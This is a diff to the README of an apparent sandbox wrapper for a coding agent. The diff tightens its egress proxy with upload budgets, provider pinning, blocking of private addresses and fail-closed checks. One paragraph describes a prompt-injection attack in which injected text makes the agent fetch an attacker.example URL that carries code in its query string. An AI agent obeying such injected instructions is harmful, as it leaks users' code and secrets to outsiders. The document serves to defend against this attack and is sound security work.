@@ -220,6 +220,7 @@ The wrapper reads these environment variables:
 | `PI_DOCKER_LOG_DIR` | `~/.local/state/pi-docker/logs` | Decision logs of levels 2 and 3, one file per session. |
 | `PI_DOCKER_GUARD` | `1` | `0` turns pi-guard off and skips building its image. |
 | `PI_DOCKER_GUARD_THRESHOLD` | `0.92` | Score from which pi-guard flags a page. |
+| `PI_DOCKER_WEB_BUDGET` | `512k` | Bytes of URLs and headers a level 2 or 3 session may send to hosts that are not allowed. |
 | `PI_DOCKER_PROVIDERS` | `anthropic` | Model providers to allow, separated by spaces. Names from [`proxy/providers.txt`](proxy/providers.txt). |
 | `PI_DOCKER_ALLOW` | none | Hosts pi may send data to, separated by spaces. |
 | `PI_DOCKER_CONFIG_DIR` | `~/.config/pi-docker` | Folder of the allow file, `allow.txt`. |
@@ -296,13 +297,23 @@ Level 2 decrypts the traffic with a CA that is created for one session and
 whose key never leaves the proxy. pi trusts only that CA. The proxy then:
 
 - **pins the provider:** it learns your credentials from pi's login and from
-  `--env` variables once at the start, and from token refreshes during the
-  session. A request to a provider host with any other key gets a 403.
+  `--env` variables once at the start, and from refreshes of your own token
+  during the session. A request to a provider host with any other key, with a
+  key twice, with a key in its body, or an upload without any key gets a
+  403. Cookies never reach a provider host.
+- **keeps login hosts for logins:** during a session, a login host only
+  takes a refresh of your own token. New logins happen with
+  `pi-docker --login`, outside the proxy.
 - **refuses domain fronting:** a `Host` header that names another host than
   the connection gets a 403.
 - **masks secrets and personal data** in URLs, headers and bodies, see below.
 - **allows HTTP only:** raw TCP in a tunnel, other ports and UDP are refused.
   Connections are lazy, so a blocked host is never even looked up.
+- **keeps the web public:** a web host that resolves to your network, the
+  host or the cloud metadata service is refused, unless you allowed it.
+- **fails closed:** a request the proxy cannot judge, such as one with a body
+  it cannot decode, is refused, and the session does not start when the
+  checks fail to load.
 - **logs every decision** to `~/.local/state/pi-docker/logs`, outside the
   container. Masked values never appear in the log.
 
@@ -343,8 +354,10 @@ prose or a key split across lines.
 A coding agent without the web is half an agent: no docs, no issues, no
 release notes. So at levels 2 and 3, pi may read any website. What it cannot
 do is send data to one: a `POST`, `PUT`, `PATCH` or `DELETE`, a `GET` with a
-body, a WebSocket and any URL longer than 1024 characters are refused, unless
-the host is on your list. Anything pi does send is masked first.
+body or trailers, a WebSocket, any URL longer than 1024 characters and
+headers larger than 4 KiB are refused, unless the host is on your list.
+Anything pi does send is masked first. Only the public internet counts as
+the web: addresses on your network need an allowed host.
 
 When pi works on an API, it needs to send data. The refusal tells pi what to
 say, and pi tells you:
@@ -381,8 +394,11 @@ cannot add a host to it. Only you can.
 **What this does not stop:** a read can still carry data. A prompt injection
 can make pi fetch `https://attacker.example/?q=<some code>`, and the attacker
 reads the query in their logs. Known secret formats are masked in the URL, and
-the URL length limit keeps this small, but ordinary code and prose go through.
-Levels 2 and 3 stop uploads, not small leaks through URLs.
+ordinary code and prose go through. Each URL is short, but many reads add up,
+so a session may send at most 512 KiB in URLs and headers to hosts that are
+not allowed (`PI_DOCKER_WEB_BUDGET`); after that, reads stop until the next
+session. Levels 2 and 3 stop uploads and bound leaks through reads; they do
+not stop them. For a project where this matters, use level 1.
 
 Every web page that comes back is read by **pi-guard** first: a local
 prompt injection classifier
